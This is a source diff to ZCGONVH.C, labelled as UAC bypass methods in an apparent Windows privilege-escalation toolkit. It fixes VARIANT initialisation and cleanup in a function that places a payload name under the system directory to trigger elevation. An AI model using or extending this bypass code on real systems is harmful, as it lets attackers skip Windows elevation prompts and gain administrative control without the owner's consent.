@@ -4,9 +4,9 @@
 *
 *  TITLE:       ZCGONVH.C
 *
-*  VERSION:     3.70
+*  VERSION:     3.72
 *
-*  DATE:        07 May 2026
+*  DATE:        13 Dec 2026
 *
 *  UAC bypass methods based on zcgonvh original work.
 *
@@ -392,8 +392,10 @@ HRESULT ucmxTriggerDiagProfile(
     VARIANTARG values[2];
     WCHAR szTarget[MAX_PATH * 2];
 
-    values[0].bstrVal = NULL;
-    values[1].bstrVal = NULL;
+    VariantInit(&values[0]);
+    VariantInit(&values[1]);
+    values[0].vt = VT_BSTR; values[0].bstrVal = NULL;
+    values[1].vt = VT_BSTR; values[1].bstrVal = NULL;
 
     do {
 
@@ -449,9 +451,6 @@ HRESULT ucmxTriggerDiagProfile(
 
         RtlSecureZeroMemory(&dispatchParams, sizeof(dispatchParams));
 
-        VariantInit(&values[0]);
-        VariantInit(&values[1]);
-
         _strcpy(szTarget, g_ctx->szSystemDirectory);
         _strcat(szTarget, lpPayloadName);
 
@@ -490,8 +489,8 @@ HRESULT ucmxTriggerDiagProfile(
 
     } while (FALSE);
 
-    if (values[0].bstrVal) SysFreeString(values[0].bstrVal);
-    if (values[1].bstrVal) SysFreeString(values[1].bstrVal);
+    VariantClear(&values[0]);
+    VariantClear(&values[1]);
 
     if (methodName)
         SysFreeString((BSTR)methodName);
